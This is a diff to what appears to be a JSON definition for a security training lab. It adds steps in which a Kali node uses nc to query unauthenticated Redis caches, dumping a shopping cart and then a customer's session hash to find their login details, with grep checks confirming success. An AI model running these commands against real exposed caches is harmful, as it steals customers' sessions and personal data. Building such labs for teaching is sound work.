@@ -13,11 +13,21 @@
     {
       "title": "Read what is in the first one",
       "on_node": "kali",
-      "command": "printf 'GET cart:1042\\r\\nQUIT\\r\\n' | timeout 8 nc cache01 6379 | tee /tmp/cart.txt",
+      "command": "printf 'HGETALL cart:1042\\r\\nQUIT\\r\\n' | timeout 8 nc cache01 6379 | tee /tmp/cart.txt",
       "verify": {
         "kind": "exec",
         "on_node": "kali",
-        "command": "grep -q tea /tmp/cart.txt"
+        "command": "grep -q customer /tmp/cart.txt"
+      }
+    },
+    {
+      "title": "Find a customer's login in the second one",
+      "on_node": "kali",
+      "command": "KEY=$(printf 'KEYS session:*\\r\\nQUIT\\r\\n' | timeout 8 nc cache02 6379 | tr -d '\\r' | grep -m1 '^session:'); printf 'HGETALL %s\\r\\nQUIT\\r\\n' \"$KEY\" | timeout 8 nc cache02 6379 | tee /tmp/session.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q '@mail.example' /tmp/session.txt"
       }
     },
     {
